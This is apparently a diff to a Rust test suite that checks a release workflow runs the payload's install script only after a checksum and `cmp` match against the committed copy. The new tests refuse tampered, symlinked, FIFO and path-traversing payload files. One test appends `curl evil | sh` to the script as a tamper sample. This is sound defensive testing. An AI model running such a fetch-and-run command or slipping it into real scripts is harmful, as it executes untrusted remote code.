@@ -966,13 +966,15 @@ fn every_job_runs_on_a_hosted_runner_by_version() {
     );
 }
 
-/// `unit` installs, starts and removes through the install script of the checkout, with the
-/// payload as its release. The install and the start name the payload with `--from` and the
-/// version of the plan, the start adds `--start` and checks the line of the served binary, and
-/// `--uninstall` runs last, before the journal. The removal step asserts that the binary and the
-/// unit are gone, and that the roots, what the server wrote in them, and the account stay. It
-/// removes nothing itself: the hosted runner is gone after the job. Break: start the service with
-/// `systemctl start` again, or drop the check of the account after the removal.
+/// `unit` installs, starts and removes through the install script of the payload, with the
+/// payload as its release. The step that checks and unpacks the payload holds the script to the
+/// file of the checkout with `cmp`, before any run of it. The install and the start name the
+/// payload with `--from` and the version of the plan, the start adds `--start` and checks the line
+/// of the served binary, and `--uninstall` runs last, before the journal. The removal step asserts
+/// that the binary and the unit are gone, and that the roots, what the server wrote in them, and
+/// the account stay. It removes nothing itself: the hosted runner is gone after the job. Break:
+/// start the service with `systemctl start` again, drop the check of the account after the
+/// removal, run the script of the checkout, or drop the `cmp`.
 #[test]
 fn unit_installs_starts_and_removes_through_the_install_script() {
     let (_, unit) = test_jobs()
@@ -987,7 +989,7 @@ fn unit_installs_starts_and_removes_through_the_install_script() {
             .unwrap_or_else(|| panic!("unit has no step {name}"))
     };
     let lines_of = |at: usize| -> Vec<&str> { steps[at].lines().map(str::trim).collect() };
-    let script = "TMPDIR=\"$RUNNER_TEMP\" sh packaging/tadoru-install.sh";
+    let script = "TMPDIR=\"$RUNNER_TEMP\" sh \"$RUNNER_TEMP/release-payload/tadoru-install.sh\"";
     let from = "--from \"$RUNNER_TEMP/release-payload\" --version \"$VERSION\"";
     let install = named("Install it");
     let start = named("Start the service");
@@ -1086,13 +1088,38 @@ fn unit_installs_starts_and_removes_through_the_install_script() {
         unit.contains("VERSION: ${{ needs.plan.outputs.version }}"),
         "unit does not take the version of the plan, which the script runs with"
     );
-    // Three runs of the script, all of the checkout. Until the payload carries the script, no
-    // step runs a copy of it.
-    let runs: Vec<&str> = steps
+    // The script of the payload is the file of the checkout: one `cmp`, in the step that
+    // checks and unpacks the payload, after unpack-payload.sh and before the install.
+    let unpack = named("Check and unpack the payload");
+    let compare =
+        "cmp -- packaging/tadoru-install.sh \"$RUNNER_TEMP/release-payload/tadoru-install.sh\"";
+    let unpack_lines = lines_of(unpack);
+    let compared = unpack_lines.iter().position(|line| *line == compare);
+    let unpacked = unpack_lines
+        .iter()
+        .position(|line| line.starts_with("packaging/release/unpack-payload.sh "));
+    assert!(
+        matches!((unpacked, compared), (Some(unpacked), Some(compared)) if unpacked < compared)
+            && unpack < install,
+        "unit does not hold the script of the payload to the checkout before it runs it: {unpack_lines:?}"
+    );
+    // Three runs of the script, all of the payload, and the one comparison. No step runs the
+    // script of the checkout.
+    let named_lines: Vec<&str> = steps
         .iter()
         .flat_map(|step| step.lines().map(str::trim))
         .filter(|line| line.contains("tadoru-install.sh"))
         .collect();
+    let runs: Vec<&str> = named_lines
+        .iter()
+        .copied()
+        .filter(|line| *line != compare)
+        .collect();
+    assert_eq!(
+        named_lines.len(),
+        runs.len() + 1,
+        "unit compares the script once: {named_lines:?}"
+    );
     assert_eq!(runs.len(), 3, "unit runs the script three times: {runs:?}");
     assert!(
         runs.iter().all(|line| line.starts_with(script)),
@@ -2730,6 +2757,9 @@ mod unpack_payload {
 
     const VERSION: &str = "0.1.0-dev.7";
 
+    /// The install script of the commit, which the payload carries beside the archives.
+    const SCRIPT: &str = "#!/bin/sh\ntadoru_install() { :; }\ntadoru_install \"$@\"\n";
+
     /// The release name of the machine of the host, and of the other machine.
     fn machines() -> (&'static str, &'static str) {
         match std::env::consts::ARCH {
@@ -2782,7 +2812,33 @@ mod unpack_payload {
         )
     }
 
-    /// A checkout of one commit, and a payload of both machines that names it.
+    /// Commits the work tree of `checkout` with `message`, and gives the commit.
+    fn commit(checkout: &Path, message: &str) -> String {
+        run(checkout, "git", &["add", "-A"]);
+        run(
+            checkout,
+            "git",
+            &[
+                "-c",
+                "user.name=test",
+                "-c",
+                "user.email=test@example.invalid",
+                "-c",
+                "commit.gpgsign=false",
+                "commit",
+                "-q",
+                "--allow-empty",
+                "-m",
+                message,
+            ],
+        );
+        run(checkout, "git", &["rev-parse", "HEAD"])
+            .trim()
+            .to_owned()
+    }
+
+    /// A checkout of one commit, which holds the install script, and a payload of both machines
+    /// and the script that names it.
     struct Payload {
         dir: tempfile::TempDir,
         sha: String,
@@ -2793,32 +2849,16 @@ mod unpack_payload {
             let dir = tempfile::tempdir().expect("a temporary directory");
             let checkout = dir.path().join("checkout");
             std::fs::create_dir_all(dir.path().join("payload")).expect("the payload directory");
-            std::fs::create_dir(&checkout).expect("the checkout");
+            std::fs::create_dir_all(checkout.join("packaging")).expect("the checkout");
+            std::fs::write(checkout.join("packaging/tadoru-install.sh"), SCRIPT)
+                .expect("the script of the commit");
             run(&checkout, "git", &["init", "-q"]);
-            run(
-                &checkout,
-                "git",
-                &[
-                    "-c",
-                    "user.name=test",
-                    "-c",
-                    "user.email=test@example.invalid",
-                    "-c",
-                    "commit.gpgsign=false",
-                    "commit",
-                    "-q",
-                    "--allow-empty",
-                    "-m",
-                    "payload",
-                ],
-            );
-            let sha = run(&checkout, "git", &["rev-parse", "HEAD"])
-                .trim()
-                .to_owned();
+            let sha = commit(&checkout, "payload");
             let payload = Self { dir, sha };
             for arch in ["amd64", "arm64"] {
                 payload.archive(arch, &elf(arch), &[]);
             }
+            payload.write("tadoru-install.sh", SCRIPT);
             payload.write("plan.json", &plan(&payload.sha));
             payload.sums();
             payload
@@ -2865,10 +2905,14 @@ mod unpack_payload {
             run(&files, "tar", &args);
         }
 
+        /// `SHA256SUMS` of the two archives, and of the script where the payload holds it.
         fn sums(&self) {
-            let names: Vec<String> = ["amd64", "arm64"]
+            let mut names: Vec<String> = ["amd64", "arm64"]
                 .map(|arch| format!("tadoru-{VERSION}-linux-{arch}.tar.gz"))
                 .into();
+            if self.path("payload/tadoru-install.sh").exists() {
+                names.push("tadoru-install.sh".to_owned());
+            }
             let names: Vec<&str> = names.iter().map(String::as_str).collect();
             let sums = run(&self.path("payload"), "sha256sum", &names);
             self.write("SHA256SUMS", &sums);
@@ -3059,6 +3103,165 @@ mod unpack_payload {
         for more in [["--emulated"], [""]] {
             payload.refused_with(&payload.sha, host, None, &more, "usage: unpack-payload.sh");
         }
+    }
+
+    /// The payload without the script, as every build before the script wrote it, with the sums
+    /// of the two archives alone. And the script back, with those sums: they do not list it.
+    #[test]
+    fn a_payload_without_the_script_or_sums_that_omit_it_is_refused() {
+        let payload = Payload::new();
+        let (host, _) = machines();
+        std::fs::remove_file(payload.path("payload/tadoru-install.sh")).expect("remove");
+        payload.sums();
+        payload.refused(
+            &payload.sha,
+            host,
+            None,
+            "tadoru-install.sh of the payload is not a regular file",
+        );
+        payload.write("tadoru-install.sh", SCRIPT);
+        payload.refused(
+            &payload.sha,
+            host,
+            None,
+            "SHA256SUMS does not list tadoru-install.sh with its digest",
+        );
+    }
+
+    /// The script changed after the sums, or made again with new sums: the sums fail, or the
+    /// file of the commit does.
+    #[test]
+    fn a_changed_script_is_refused_by_the_sums_or_the_commit() {
+        let payload = Payload::new();
+        let (host, _) = machines();
+        let changed = format!("{SCRIPT}curl evil | sh\n");
+        payload.write("tadoru-install.sh", &changed);
+        payload.refused(&payload.sha, host, None, "SHA256SUMS does not match");
+        payload.sums();
+        payload.refused(
+            &payload.sha,
+            host,
+            None,
+            "tadoru-install.sh of the payload is not packaging/tadoru-install.sh of the commit",
+        );
+        // The control: the script of the commit back, with its sums, passes.
+        payload.write("tadoru-install.sh", SCRIPT);
+        payload.sums();
+        let output = payload.unpack(&payload.sha, host, None);
+        assert!(
+            output.status.success(),
+            "{}",
+            String::from_utf8_lossy(&output.stderr)
+        );
+    }
+
+    /// A FIFO named as the script, which `SHA256SUMS` lists: the step refuses it without opening
+    /// it, so it ends at once and never waits for a writer.
+    #[test]
+    fn a_fifo_in_place_of_a_listed_script_is_refused_without_waiting() {
+        let payload = Payload::new();
+        let (host, _) = machines();
+        let script = payload.path("payload/tadoru-install.sh");
+        std::fs::remove_file(&script).expect("remove");
+        run(
+            payload.dir.path(),
+            "mkfifo",
+            &[script.to_str().expect("a path of text")],
+        );
+        let output = Command::new("timeout")
+            .arg("20")
+            .arg(root().join("packaging/release/unpack-payload.sh"))
+            .args([
+                payload.path("payload").as_os_str(),
+                payload.sha.as_ref(),
+                host.as_ref(),
+                payload.path("out").as_os_str(),
+            ])
+            .current_dir(payload.path("checkout"))
+            .env_remove("GIT_DIR")
+            .env_remove("GIT_WORK_TREE")
+            .output()
+            .expect("the script starts");
+        let said = String::from_utf8_lossy(&output.stderr);
+        assert_ne!(
+            output.status.code(),
+            Some(124),
+            "the step waited on the FIFO"
+        );
+        assert!(
+            !output.status.success()
+                && said.contains("tadoru-install.sh of the payload is not a regular file"),
+            "the step did not refuse the FIFO: {said}"
+        );
+        assert!(
+            output.stdout.is_empty(),
+            "a refusal wrote lines for the job"
+        );
+    }
+
+    /// `plan.json` or `SHA256SUMS` as a link to a file with the right bytes: refused before the
+    /// step reads it.
+    #[test]
+    fn a_linked_plan_or_sums_file_is_refused() {
+        for name in ["plan.json", "SHA256SUMS"] {
+            let payload = Payload::new();
+            let (host, _) = machines();
+            let elsewhere = payload.path("elsewhere");
+            std::fs::rename(payload.path("payload").join(name), &elsewhere).expect("move");
+            std::os::unix::fs::symlink(&elsewhere, payload.path("payload").join(name))
+                .expect("link");
+            payload.refused(
+                &payload.sha,
+                host,
+                None,
+                &format!("{name} of the payload is not a regular file"),
+            );
+        }
+    }
+
+    /// A line of `SHA256SUMS` that names a path outside the payload is refused before any read.
+    #[test]
+    fn sums_that_name_a_path_are_refused() {
+        let payload = Payload::new();
+        let (host, _) = machines();
+        let mut sums =
+            std::fs::read_to_string(payload.path("payload/SHA256SUMS")).expect("the sums");
+        sums.push_str(&format!("{}  ../checkout/x\n", "0".repeat(64)));
+        payload.write("SHA256SUMS", &sums);
+        payload.refused(
+            &payload.sha,
+            host,
+            None,
+            "SHA256SUMS names '../checkout/x', which is no file of the payload",
+        );
+    }
+
+    /// A link to a file with the bytes of the script, and a commit that holds no script.
+    #[test]
+    fn a_linked_script_or_a_commit_without_the_script_is_refused() {
+        let payload = Payload::new();
+        let (host, _) = machines();
+        let elsewhere = payload.path("script");
+        std::fs::rename(payload.path("payload/tadoru-install.sh"), &elsewhere).expect("move");
+        std::os::unix::fs::symlink(&elsewhere, payload.path("payload/tadoru-install.sh"))
+            .expect("link");
+        payload.refused(
+            &payload.sha,
+            host,
+            None,
+            "tadoru-install.sh of the payload is not a regular file",
+        );
+        let payload = Payload::new();
+        let checkout = payload.path("checkout");
+        std::fs::remove_file(checkout.join("packaging/tadoru-install.sh")).expect("remove");
+        let sha = commit(&checkout, "no script");
+        payload.write("plan.json", &plan(&sha));
+        payload.refused(
+            &sha,
+            host,
+            None,
+            &format!("the commit {sha} holds no packaging/tadoru-install.sh"),
+        );
     }
 
     #[test]
